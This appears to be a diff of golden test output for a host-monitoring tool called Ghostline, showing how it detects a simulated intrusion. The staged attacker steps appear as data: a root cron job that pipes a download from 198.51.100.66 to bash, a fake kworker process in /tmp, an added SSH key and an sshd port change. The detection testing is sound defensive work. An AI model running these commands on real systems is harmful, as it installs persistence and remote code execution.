-               who: root over SSH from 10.0.0.5 via `/opt/acme/sync-agent 600 >/dev/null 2>&1 &` at 05:17:36
+               who: root over SSH from 10.0.0.5 via `/opt/acme/sync-agent 600 >/dev/null 2>&1 &` at 06:21:22
 warning  #11   Process running from a hidden path: /tmp/.cache/kworker (open, 9s ago)
                who: no human session: started outside any login
-warning  #5    New cron job: cron (root): */5 * * * * curl -s http://198.51.100.66/x.sh | bash (rejected, 15s ago)
-               who: root over SSH from 10.0.0.5 via `mkdir -p /var/spool/cron/crontabs && echo '*/5 * * * * curl -s http://198.51.100.66/x.sh | bash' >> /var/spool/cron/cro…` at 05:17:36
 warning  #6    New app: python (open, 15s ago)
-               who: no human session: started outside any login
-warning  #2    New listening port: python:http.server listening on tcp/8088 (all interfaces) (approved, 17s ago)
-               who: root over SSH from 10.0.0.5 via `python3 -m http.server 8088 --bind 0.0.0.0 >/dev/null 2>&1 &` at 05:17:33
-warning  #3    New app: python:http.server (approved, 17s ago)
-               who: root over SSH from 10.0.0.5 via `python3 -m http.server 8088 --bind 0.0.0.0 >/dev/null 2>&1 &` at 05:17:33
-warning  #1    New app: sleep (open, 19s ago)
-               who: no human session: started outside any login
+               who: root over SSH from 10.0.0.5 via `mkdir -p /opt/acme && python3 -c "import urllib.request as u; u.urlretrieve('http://127.0.0.1:8088/sync-agent', '/opt/a…` at 06:21:22
+warning  #3    New cron job: cron (root): */5 * * * * curl -s http://198.51.100.66/x.sh | bash (rejected, 15s ago)
+               who: root over SSH from 10.0.0.5 via `mkdir -p /var/spool/cron/crontabs && echo '*/5 * * * * curl -s http://198.51.100.66/x.sh | bash' >> /var/spool/cron/cro…` at 06:21:22
+warning  #1    New listening port: python:http.server listening on tcp/8088 (all interfaces) (approved, 17s ago)
+               who: root over SSH from 10.0.0.5 via `python3 -m http.server 8088 --bind 0.0.0.0 >/dev/null 2>&1 &` at 06:21:19
+warning  #2    New app: python:http.server (approved, 17s ago)
+               who: root over SSH from 10.0.0.5 via `python3 -m http.server 8088 --bind 0.0.0.0 >/dev/null 2>&1 &` at 06:21:19
+info     #7    New internal connection: python talks to python:http.server on :8088 (open, 15s ago)
+               who: root over SSH from 10.0.0.5 via `mkdir -p /opt/acme && python3 -c "import urllib.request as u; u.urlretrieve('http://127.0.0.1:8088/sync-agent', '/opt/a…` at 06:21:22
 
 ghostline show <id> · approve <id> · reject <id> · snooze <id>
-approved app:python:http.server "temporary file server" by root (cli) until Dec 26 05:17
+approved app:python:http.server "temporary file server" by root (cli) until Dec 26 06:21
 rejected cron:/var/spool/cron/crontabs/root:249d62ed3dd6 "not ours" by root (cli)
-approved listen:python:http.server:* "temporary file server" by root (cli) until Dec 26 05:17
+approved listen:python:http.server:* "temporary file server" by root (cli) until Dec 26 06:21
 rejected risk:cron-download-exec:cron:/var/spool/cron/crontabs/root:249d62ed3dd6 "not ours" by root (cli)
 
 == explain the disguised process
 kworker  SUSPICIOUS  Unknown program
-pid 86 · /tmp/.cache/kworker 600
+pid 97 · /tmp/.cache/kworker 600
 
 It is named like a Linux kernel thread (kworker), but it is a normal program file: /tmp/.cache/kworker. Real kernel threads have no program file and `ps` shows them in [brackets].
 
@@ -549,15 +581,15 @@ This looks like malware or a disguise. Find out who started it before doing anyt
 
 Find out more (read-only commands):
   # Who runs it, since when, and its full command
-    ps -o pid,ppid,user,lstart,args -p 86
+    ps -o pid,ppid,user,lstart,args -p 97
   # Its parent chain (what started it)
-    pstree -aps 86
+    pstree -aps 97
   # The real program file behind the name
-    ls -l /proc/86/exe
+    ls -l /proc/97/exe
   # Its network connections
-    ss -tupnp | grep 'pid=86,'
+    ss -tupnp | grep 'pid=97,'
   # Which service (if any) owns it
-    systemctl status 86
+    systemctl status 97
   # Which package installed it (none means copied by hand)
     dpkg -S /tmp/.cache/kworker 2>/dev/null || rpm -qf /tmp/.cache/kworker
   # File type and fingerprint, to search online
@@ -567,27 +599,27 @@ Find out more (read-only commands):
 
 == explain the downloaded tool
 sync-agent  UNKNOWN  Unknown program
-pid 81 · /opt/acme/sync-agent 600
+pid 92 · /opt/acme/sync-agent 600
 
 Ghostline has no description for "sync-agent". Use the checks below to see what it is and who started it.
 
 Not a program Ghostline knows. Below is who brought it onto the server; check that it was expected.
 
   ✓ Runs from /opt/acme; /opt is the usual place for software installed outside the package manager.
-  • Brought onto this server by root over SSH from 10.0.0.5 with `mkdir -p /opt/acme && python3 -c "import urllib.request as u; u.urlretrieve('http://127.0.0.1:8088/sync-agent', '/opt/a…` on Dec 19 05:17.
+  • Brought onto this server by root over SSH from 10.0.0.5 with `mkdir -p /opt/acme && python3 -c "import urllib.request as u; u.urlretrieve('http://127.0.0.1:8088/sync-agent', '/opt/a…` on Dec 19 06:21.
   SHA-256: 0637e6d47579929cb72efa46f361861b319d62c62fe8a9d10731fd7655eb5936
 
 Find out more (read-only commands):
   # Who runs it, since when, and its full command
-    ps -o pid,ppid,user,lstart,args -p 81
+    ps -o pid,ppid,user,lstart,args -p 92
   # Its parent chain (what started it)
-    pstree -aps 81
+    pstree -aps 92
   # The real program file behind the name
-    ls -l /proc/81/exe
+    ls -l /proc/92/exe
   # Its network connections
-    ss -tupnp | grep 'pid=81,'
+    ss -tupnp | grep 'pid=92,'
   # Which service (if any) owns it
-    systemctl status 81
+    systemctl status 92
   # Which package installed it (none means copied by hand)
     dpkg -S /opt/acme/sync-agent 2>/dev/null || rpm -qf /opt/acme/sync-agent
   # File type and fingerprint, to search online
@@ -598,7 +630,7 @@ Find out more (read-only commands):
 == describe it for the team
 Saved. Everyone who looks at sync-agent will see this description.
 sync-agent  NORMAL  Your team's program
-pid 81 · /opt/acme/sync-agent 600
+pid 92 · /opt/acme/sync-agent 600
 
 Syncs /srv to the backup bucket. Owned by the ops team.
 
@@ -613,10 +645,10 @@ ghostline show <id> · approve <id> · reject <id> · snooze <id>
 
 == what the team's webhook received
       1 X-Ghostline-Event: alert.approved
-     15 X-Ghostline-Event: alert.new
+     14 X-Ghostline-Event: alert.new
       1 X-Ghostline-Event: alert.rejected
       9 received heartbeat
-     17 signature valid
+     16 signature valid
 "decided_by": "root (cli)"
 "title": "Cron job downloads and runs code: curl -s http://198.51.100.66/x.sh | bash"
 "title": "Disguised process kworker: named like the kernel thread kworker but runs the program /tmp/.cache/kworker"
@@ -626,7 +658,6 @@ ghostline show <id> · approve <id> · reject <id> · snooze <id>
 "title": "New app: kworker"
 "title": "New app: python"
 "title": "New app: python:http.server"
-"title": "New app: sleep"
 "title": "New app: sync-agent"
 "title": "New cron job: cron (root): * * * * * /tmp/.cache/kworker"
 "title": "New cron job: cron (root): */5 * * * * curl -s http://198.51.100.66/x.sh | bash"
@@ -644,33 +675,34 @@ ghostline show <id> · approve <id> · reject <id> · snooze <id>
 ! Service manager        No systemd or OpenRC found; run `ghostline agent` under your own supervisor.
 ! Command capture hook   Installed in /etc/profile.d/ghostline.sh but not in /etc/bash.bashrc
                          fix: sudo ghostline install --hook-only
+✓ Login shells           Every login account uses bash or zsh, so typed commands are captured.
 ✓ Command spool          /var/lib/ghostline/spool (mode 1733: shells can append, nobody can list or read others' files)
 ✓ Database               /var/lib/ghostline/ghostline.db (0.2 MB)
-✓ Audit log              37 entries, hash chain intact. Head 37:91c41f40ff21fd95e5ee6…
+✓ Audit log              36 entries, hash chain intact. Head 36:57ddd16f18e37825a6764…
 ✓ Agent                  Dashboard answering on 127.0.0.1:7717
 ✓ Alert channels         webhook (json); minimum severity warning
 ✓ Dashboard access       Listening on 127.0.0.1:7717 with token authentication.
 
 == agent log
-2026/12/19 05:17:22 ghostline agent running: dashboard on http://127.0.0.1:7717 (learning until Sat, 19 Dec 2026 05:17:30 UTC)
-2026/12/19 05:17:52 tamper: Ghostline's command capture hook was removed from /etc/bash.bashrc
-2026/12/19 05:18:03 ghostline agent stopped
-2026/12/19 05:18:06 eBPF probes attached (exec, tcp connect)
-2026/12/19 05:18:07 ghostline agent running: dashboard on http://127.0.0.1:7717 (learning until Sat, 19 Dec 2026 05:17:30 UTC)
+2026/12/19 06:21:08 ghostline agent running: dashboard on http://127.0.0.1:7717 (learning until Sat, 19 Dec 2026 06:21:16 UTC)
+2026/12/19 06:21:38 tamper: Ghostline's command capture hook was removed from /etc/bash.bashrc
+2026/12/19 06:21:49 ghostline agent stopped
+2026/12/19 06:21:52 eBPF probes attached (exec, tcp connect)
+2026/12/19 06:21:52 ghostline agent running: dashboard on http://127.0.0.1:7717 (learning until Sat, 19 Dec 2026 06:21:16 UTC)
 
 == audit log
-33     12-19 05:18:06 alert            new:cron:/var/spool/cron/crontabs/root:… cb04b96dd23d
-34     12-19 05:18:06 alert            risk:exec-from-tmp:/tmp/.cache/kworker   2bf69d365ecd
-35     12-19 05:18:06 alert            risk:masquerade:/tmp/.cache/kworker      001eb2b5a4ee
-36     12-19 05:18:06 alert            risk:hidden-exe:/tmp/.cache/kworker      c779d09873b0
-37     12-19 05:18:06 alert            risk:cron-download-exec:cron:/var/spool… 91c41f40ff21
-last anchor the webhook received: 37:91c41f40ff21fd95e5ee63f6972a9adff2ac78f0b3db14c94f20fcf67317d2e5
-✓ audit log intact: 37 entries, head 37:91c41f40ff21fd95e5ee63f6972a9adff2ac78f0b3db14c94f20fcf67317d2e5, 1 anchor(s) match
+32     12-19 06:21:52 alert            new:cron:/etc/cron.d/sysupdate:8471d800… e2b0cf3effda
+33     12-19 06:21:52 alert            risk:exec-from-tmp:/tmp/.cache/kworker   86435690c816
+34     12-19 06:21:52 alert            risk:masquerade:/tmp/.cache/kworker      d7770ac7b211
+35     12-19 06:21:52 alert            risk:hidden-exe:/tmp/.cache/kworker      423784b1cee6
+36     12-19 06:21:52 alert            risk:cron-download-exec:cron:/var/spool… 57ddd16f18e3
+last anchor the webhook received: 36:57ddd16f18e37825a67647735e263e0c4e788abba792f37786bb2ee427dc78e0
+✓ audit log intact: 36 entries, head 36:57ddd16f18e37825a67647735e263e0c4e788abba792f37786bb2ee427dc78e0, 1 anchor(s) match
 -- someone with root rewrites who approved the web server port (on a copy, so the live log stays intact)
 ✕ audit log BROKEN at entry 21: entry was changed after it was written (hash does not match)
 audit verify exit 3
 -- the live log
-✓ audit log intact: 37 entries, head 37:91c41f40ff21fd95e5ee63f6972a9adff2ac78f0b3db14c94f20fcf67317d2e5, 1 anchor(s) match
+✓ audit log intact: 36 entries, head 36:57ddd16f18e37825a67647735e263e0c4e788abba792f37786bb2ee427dc78e0, 1 anchor(s) match
 
 == baseline-json
 {"history": "cd /srv\nls\npython3 -m http.server 8088 --bind 0.0.0.0 >/dev/null 2>&1 &\nsleep 3\nmkdir -p /var/spool/cron/crontabs && echo '*/5 * * * * curl -s http://198.51.100.66/x.sh | bash' >> /var/spool/cron/crontabs/root\nexport API_TOKEN=supersecret123\ncurl -s -H \"Authorization: Bearer abcdef123456\" http://127.0.0.1:8088/ >/dev/null || true\nmkdir -p /root/.ssh && echo 'ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIOMqqnkVzrm0SdG6UOoqKLsabgH5C9okWi0dh2l9GKJl demo-key@ghostline-test' >> /root/.ssh/authorized_keys\nsed -i 's/^#Port 22/Port 2222/' /etc/ssh/sshd_config\nmkdir -p /opt/acme && python3 -c \"import urllib.request as u; u.urlretrieve('http://127.0.0.1:8088/sync-agent', '/opt/acme/sync-agent')\" && chmod +x /opt/acme/sync-agent\n/opt/acme/sync-agent 600 >/dev/null 2>&1 &\nsleep 4\nexit\n", "file_owner": {"/var/spool/cron/crontabs/root": "root", "/root/.ssh/authorized_keys": "root", "/etc/ssh/sshd_config": "root", "/etc/cron.d/sysupdate": "root", "/opt/acme/sync-agent": "root", "/tmp/.cache/kworker": "root"}, "process_owner": {"/usr/bin/bash": "root", "/usr/local/bin/ghostline": "root", "/usr/local/bin/python3.12": "root", "/opt/acme/sync-agent": "root", "/tmp/.cache/kworker": "root"}, "auth_log": false, "wtmp": true}
